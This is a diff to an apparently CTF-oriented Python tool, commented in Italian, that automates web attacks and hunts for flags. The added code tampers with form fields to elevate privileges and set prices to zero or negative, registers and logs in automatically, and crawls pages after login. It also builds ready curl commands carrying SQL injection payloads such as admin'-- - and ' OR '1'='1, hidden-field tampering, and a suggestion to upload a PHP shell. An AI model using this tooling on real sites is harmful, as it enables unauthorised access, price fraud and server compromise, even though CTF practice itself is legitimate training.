@@ -216,7 +216,7 @@ def elevate(value):
     v = value or ""
     out = list(_forge_variants(v))                 # false->true, user->admin, +base64
     if re.fullmatch(r'\d+', v):                     # contatori/prezzi/punteggi
-        out += ["99999999", "2147483647", str(int(v) + 1)]
+        out += ["0", "-1", "99999999", "2147483647", str(int(v) + 1)]  # anche gratis/negativo
     if len(v) <= 6:                                 # vuoto/corto: valori tipici vincenti
         out += ["admin", "true", "1", "99999999"]
     return list(dict.fromkeys(x for x in out if x != v))
@@ -298,11 +298,13 @@ def inventory(pages):
                 continue  # form che invia a un terzo: ignora
             method = (_attr(tag, "method") or "GET").upper()  # default HTML: GET
             fields = []
-            for inp in re.findall(r'<(?:input|textarea|select)\b[^>]*>', inr, re.I):
+            for inp in re.findall(r'<(?:input|textarea|select|button)\b[^>]*>', inr, re.I):
                 nm = _attr(inp, "name")
                 if not nm:
                     continue
-                fields.append((nm, (_attr(inp, "type") or "text").lower(),
+                # <button> senza type e' un submit: va inviato (isset($_POST['login']))
+                dft = "submit" if inp[1:7].lower() == "button" else "text"
+                fields.append((nm, (_attr(inp, "type") or dft).lower(),
                                _attr(inp, "value") or ""))
             if fields:
                 forms.append({"action": action, "method": method, "fields": fields})
@@ -342,10 +344,11 @@ def attack_elevate(start, inv, got):
             _scan_resp(grab, bb, hh, f"param {k}={nv}")
             if got:
                 return got
+    tamper = {"submit", "button", "file", "image", "reset"}  # NON hidden: e' tamperabile
     for f in inv["forms"]:
-        base_data = {n: val for n, _, val in f["fields"]}  # tiene hidden/CSRF al loro valore
+        base_data = {n: val for n, _, val in f["fields"]}  # tiene gli altri al loro valore
         for (n, ty, val) in f["fields"]:
-            if ty in _SKIP_FIELD or ty == "password":
+            if ty in tamper or ty == "password":
                 continue
             for nv in elevate(val):
                 _, hh, bb, _ = _submit(f, dict(base_data, **{n: nv}), f"form {n}={nv}")
@@ -428,11 +431,56 @@ def attack_jwt(start, got):
     return got
 
 
+def _fill_login(form, user, pw):
+    """Riempie un form: campi testo -> user, campi password -> pw, il resto
+    (hidden, submit/button) resta al suo valore cosi' viene inviato."""
+    d = {}
+    for n, ty, val in form["fields"]:
+        d[n] = pw if ty == "password" else (user if ty in ("text", "email", "search",
+               "tel", "url", "") else val)
+    return d
+
+
+def attack_login_flow(start, inv, got):
+    """Tipologia utente+password: se c'e' una registrazione la fa, poi fa login e
+    scansiona la pagina di arrivo e i suoi link (la flag spesso e' nel profilo)."""
+    grab = _grab(got)
+    logins = [f for f in inv["forms"] if any(ty == "password" for _, ty, _ in f["fields"])]
+    if not logins:
+        return got
+    cred = "cysec" + format(int(time.time() * 1000) & 0xffffff, "06x")
+    host = urllib.parse.urlsplit(start).netloc
+    for f in inv["forms"]:                       # registra, se e' un form di signup
+        npw = sum(1 for _, ty, _ in f["fields"] if ty == "password")
+        txt = (f["action"] + " " + " ".join(n + v for n, ty, v in f["fields"]
+               if ty in ("submit", "button"))).lower()
+        if npw >= 2 or "regist" in txt or "signup" in txt or "sign up" in txt:
+            _submit(f, _fill_login(f, cred, cred), "register")
+            break
+    for f in logins:                             # login + scansione della landing
+        _, hh, bb, _ = _submit(f, _fill_login(f, cred, cred), "login")
+        _scan_resp(grab, bb, hh, "login")
+        if got:
+            return got
+        links = list(dict.fromkeys(re.findall(r'(?:href|src)=["\']?([^"\'>\s]+)', bb)))
+        for href in links[:8]:
+            u = urllib.parse.urljoin(f["action"], href)
+            if urllib.parse.urlsplit(u).netloc != host or _SKIP_EXT.search(u):
+                continue
+            _, h2, b2, _ = http(u, note=f"post-login {href}")
+            _scan_resp(grab, b2, h2, f"post-login {href}")
+            if got:
+                return got
+    return got
+
+
 def _auto_solve(start, inv, got):
     """Lancia gli attacchi per tecnica sull'inventario, si ferma alla prima flag."""
     print("-- Attacchi automatici (per tecnica, su tutti gli input) --")
     for name, fn in (("access control / elevazione", lambda: attack_elevate(start, inv, got)),
                      ("SQL injection", lambda: attack_sqli(inv, got)),
+                     ("login utente+password (anche registrazione)",
+                      lambda: attack_login_flow(start, inv, got)),
                      ("JWT", lambda: attack_jwt(start, got)),
                      ("LFI / command injection", lambda: attack_inject(inv, got))):
         if got:
@@ -1034,6 +1082,15 @@ def _cookie_flags(c):
             pass
 
 
+def _form_curl(f, valfn):
+    """curl gia' pronto per un form: valfn(nome,tipo,valore) decide il valore di
+    ogni campo; submit/button inviati col loro valore, file/image/reset esclusi."""
+    parts = [f'--data-urlencode "{n}={valfn(n, ty, val)}"'
+             for n, ty, val in f["fields"] if ty not in ("file", "image", "reset")]
+    verb = "-G " if f["method"] == "GET" else ""
+    return f"curl -k -i {verb}'{f['action']}' " + " ".join(parts)
+
+
 def _alternatives(url, inv, frags):
     """Costruisce le ALTERNATIVE (menu) in base a cio' che e' stato trovato.
     Ognuna ha i passi dettagliati sia da terminale sia da Chrome DevTools."""
@@ -1072,16 +1129,27 @@ def _alternatives(url, inv, frags):
     if inv["forms"]:
         f = next((x for x in inv["forms"]
                   if any(ty == "password" for _, ty, _ in x["fields"])), inv["forms"][0])
-        fnames = [n for n, ty, _ in f["fields"] if ty not in _SKIP_FIELD]
-        parts = [f'--data-urlencode "{n}=' + ("admin\'-- -" if ty not in _SKIP_FIELD else val) + '"'
-                 for n, ty, val in f["fields"] if ty != "submit" and ty != "button"]
-        verb = "-G " if f["method"] == "GET" else ""
-        cmd = f"curl -k -i {verb}'{f['action']}' " + " ".join(parts)
-        alts.append({"t": f"Form / login  (campi: {', '.join(fnames) or '-'})",
-            "term": [cmd,
-                     "se non va, cambia payload:  ' OR '1'='1   oppure   admin'#"],
-            "chrome": ["compila ogni campo con  admin'-- -  e invia",
-                       "Network: tasto destro sulla richiesta -> 'Edit and Resend'"]})
+        visible = [n for n, ty, _ in f["fields"] if ty not in _SKIP_FIELD and ty != "hidden"]
+        hidden = [n for n, ty, _ in f["fields"] if ty == "hidden"]
+        hasfile = next((n for n, ty, _ in f["fields"] if ty == "file"), None)
+        term, chrome = [], []
+        if visible:                               # login / campi testo -> SQLi
+            term += [_form_curl(f, lambda n, ty, v: "admin'-- -" if ty in
+                                ("text", "email", "search", "password", "") else v),
+                     "se non va, cambia payload:  ' OR '1'='1   oppure   admin'#"]
+            chrome.append("compila ogni campo con  admin'-- -  e invia")
+        if hidden:                                # price/id tampering sui campi nascosti
+            term.append(_form_curl(f, lambda n, ty, v: ("0" if v.lstrip("-").isdigit()
+                        else "admin") if ty == "hidden" else v)
+                        + "   (prezzo/id/ruolo falsati)")
+            chrome.append(f"F12 -> Elements: cambia i campi hidden ({', '.join(hidden)})"
+                          " a 0 / admin, poi invia")
+        if hasfile:                               # upload
+            term.append(f"carica un file col campo '{hasfile}' (es. una shell PHP .php)")
+            chrome.append("prova a caricare un file .php / .phtml invece di un'immagine")
+        chrome.append("Network: tasto destro sulla richiesta -> 'Edit and Resend'")
+        lab = ", ".join(visible + hidden) or (hasfile or "-")
+        alts.append({"t": f"Form / login  (campi: {lab})", "term": term, "chrome": chrome})
 
     if inv["params"]:
         bu, k = next(iter(inv["params"]))
